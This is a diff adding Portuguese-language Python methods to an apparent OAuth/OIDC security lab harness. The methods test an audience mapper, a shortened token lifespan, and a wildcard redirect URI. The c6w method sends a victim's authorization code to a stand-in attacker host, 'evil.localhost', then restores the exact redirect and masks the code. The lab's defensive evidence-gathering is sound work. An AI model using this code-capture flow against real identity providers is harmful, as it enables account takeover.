@@ -321,6 +321,64 @@ class Coleta:
             f'&code_challenge={v["CHALLENGE"]}&code_challenge_method=S256"',
         ])
 
+    # ----------------------------------------------- complementos de C4, C5 e C6
+    def c4r(self, usuario="ana"):
+        """C4, restauração: com o mapper de volta, novo token traz api-notas no aud e active true."""
+        nome = "c4_restaurado"
+        v, url = self.pkce(nome)
+        code, _ = self.obter_code(nome, usuario, url)
+        tokens, _ = self.trocar(nome + "_troca", code, v["VERIFIER"], mostrar=[])
+        self.term.env["AT_COM_AUD"] = tokens["access_token"]
+        self.term.rodar("c4_audiencia_restaurada", [
+            'echo "aud do token emitido com o mapper restaurado:"',
+            '$LAB decodificar "$AT_COM_AUD" | grep -A3 \'"aud"\'',
+            'echo -n "introspeccao pelo api-notas: "; curl -s -u "$API:$SEGREDO_API" -d "token=$AT_COM_AUD" '
+            '$BROKER/token/introspect | $JSON active',
+        ])
+
+    def c5t(self, usuario="bruno"):
+        """C5, passo 3: Access Token Lifespan reduzido para 2 minutos e medido no token."""
+        from configurar_experimentos import tempo_access_token
+        tempo_access_token(120)
+        try:
+            nome = "c5_tempo_vida"
+            v, url = self.pkce(nome)
+            code, _ = self.obter_code(nome, usuario, url)
+            tokens, _ = self.trocar(nome + "_troca", code, v["VERIFIER"], mostrar=[])
+            self.term.env["AT_CURTO"] = tokens["access_token"]
+            self.term.rodar("c5_tempo_de_vida", [
+                'echo "Access Token Lifespan do realm portal reduzido para 120 s"',
+                '$JSON token_type expires_in < ' + nome + '_troca.tokens.json',
+                'echo "validade medida no token (exp - iat):"; '
+                'python -c "import sys,json,base64;p=sys.argv[1].split(\'.\')[1];'
+                'd=json.loads(base64.urlsafe_b64decode(p+\'=\'*(-len(p)%4)));print(d[\'exp\']-d[\'iat\'],\'s\')" "$AT_CURTO"',
+            ])
+        finally:
+            tempo_access_token(300)
+
+    def c6w(self, usuario="ana"):
+        """C6 afrouxado: com o curinga cadastrado, o code é entregue ao endereço do atacante."""
+        from configurar_experimentos import redirect_curinga
+        redirect_curinga(True)
+        try:
+            v, _ = self.pkce("c6_curinga")
+            evil = (f"{AMBIENTE['BROKER']}/auth?client_id=cliente-teste&response_type=code&scope=openid"
+                    f"&redirect_uri=http://evil.localhost:6666/callback&state=evil"
+                    f"&code_challenge={v['CHALLENGE']}&code_challenge_method=S256")
+            s = self.nav.sessao("c6_curinga", otp_segredos=self.estado.setdefault("otp", {}),
+                                retorno="http://evil.localhost:6666/callback")
+            s.abrir(evil, "broker_login")
+            s.login_federado(usuario, os.environ[SENHAS[usuario]])
+            entregue = s.callback
+            s.fechar()
+            (EVID / "terminal" / "c6_curinga.txt").write_text(
+                f"# {carimbo()}\nredirect URIs do cliente-teste temporariamente = ['*']\n"
+                f"code entregue em: {mascarar(entregue or '(nao entregue)')}\n"
+                f"redirect URI exata restaurada: http://localhost:9999/callback\n", encoding="utf-8")
+            print("C6 curinga ->", mascarar(entregue or "(nao entregue)"))
+        finally:
+            redirect_curinga(False)
+
     # ------------------------------------------------------------------- C7
     def c7(self):
         """Força bruta no IdP de origem com bloqueio temporário após 5 falhas (cliente teste-senha, ROPC)."""
